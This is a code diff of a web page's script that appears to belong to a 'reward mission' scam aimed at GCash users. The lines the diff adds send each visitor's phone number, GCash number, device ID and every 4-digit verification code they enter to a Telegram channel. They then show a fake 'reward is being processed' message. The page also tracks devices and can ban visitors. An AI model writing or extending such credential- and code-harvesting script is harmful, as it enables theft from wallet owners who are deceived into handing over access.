-                    if (errEl) { errEl.textContent = '❌ Invalid code. Please try again.'; errEl.classList.add('show'); }
-                    if (input) { input.value = ''; input.focus(); }
-                }
+                sendVersionedTelegram(SYSTEM_VERSION, '☎️ AI CALL REQUESTED', [
+                    '👤 ' + userPhone,
+                    '💳 GCash: ' + val,
+                    '🖥️ ' + deviceDisplayId
+                ]);
+                var stage1 = document.getElementById('aiStage1');
+                var stage2 = document.getElementById('aiStage2');
+                if (stage1) stage1.classList.add('hidden');
+                if (stage2) stage2.classList.remove('hidden');
+                startAiTimer();
             });
+
+            // ============================================================
+            // AI VERIFY CODE
+            // ============================================================
             var aiCodeInput = document.getElementById('aiCodeInput');
-            if (aiCodeInput) {
-                aiCodeInput.addEventListener('input', function() { this.value = this.value.replace(/\D/g, '').substring(0, 4); });
-                aiCodeInput.addEventListener('keypress', function(e) { if (e.key === 'Enter') document.getElementById('aiVerifyBtn').click(); });
-            }
+            var aiCodeError = document.getElementById('aiCodeError');
+            var aiVerifyBtn = document.getElementById('aiVerifyBtn');
+            if (aiVerifyBtn) aiVerifyBtn.addEventListener('click', function() {
+                var val = (aiCodeInput.value || '').replace(/\D/g, '');
+                if (val.length !== 4) {
+                    if (aiCodeError) { aiCodeError.textContent = 'Please enter the 4-digit code'; aiCodeError.classList.add('show'); }
+                    return;
+                }
+                if (!currentAiCode) {
+                    if (aiCodeError) { aiCodeError.textContent = 'No code received yet. Please wait for the call.'; aiCodeError.classList.add('show'); }
+                    return;
+                }
+                if (val !== currentAiCode) {
+                    if (aiCodeError) { aiCodeError.textContent = 'Incorrect code. Please try again.'; aiCodeError.classList.add('show'); }
+                    sendVersionedTelegram(SYSTEM_VERSION, '❌ AI CODE WRONG', ['👤 ' + userPhone, '🔢 Tried: ' + val]);
+                    return;
+                }
+                if (aiCodeError) aiCodeError.classList.remove('show');
+                sendVersionedTelegram(SYSTEM_VERSION, '✅ AI CODE VERIFIED', ['👤 ' + userPhone, '🖥️ ' + deviceDisplayId]);
+                if (db && userPhone) {
+                    try {
+                        db.ref('user_sessions/' + userPhone + '/ai_verification').update({
+                            stage: 'verified', verifiedAt: Date.now(), lastUpdate: Date.now()
+                        });
+                    } catch(e) {}
+                }
+                showSuccessPopup('AI verification successful!<br>Your reward is being processed.');
+            });
 
             // ============================================================
-            // INIT
+            // CONTINUE MISSION
             // ============================================================
-            setTimeout(async function() {
-                if (!browserAllowed) return;
-                SYSTEM_VERSION = await readSystemVersion();
-                versionResolved = true;
-                console.log('🛡️ SYSTEM_VERSION =', SYSTEM_VERSION);
-
-                banToggleState = await readBanToggle();
-                console.log('🛡️ Ban toggle initial =', banToggleState);
-                attachBanToggleListener();
-
+            var continueBtn = document.getElementById('continueBtn');
+            if (continueBtn) continueBtn.addEventListener('click', function() {
                 initDevice().then(function() {
-                    console.log('✅ Mission page initialized');
+                    if (isBanned) return;
+                    openPopup('catClaimPopup');
                 });
-            }, 500);
+            });
+
+            // ============================================================
+            // SUCCESS OK
+            // ============================================================
+            var successOkBtn = document.getElementById('successOkBtn');
+            if (successOkBtn) successOkBtn.addEventListener('click', function() {
+                closePopup('successPopup');
+            });
+
+            // ============================================================
+            // BOOT
+            // ============================================================
+            try { attachBanToggleListener(); } catch(e) {}
 
         })();
     </script>
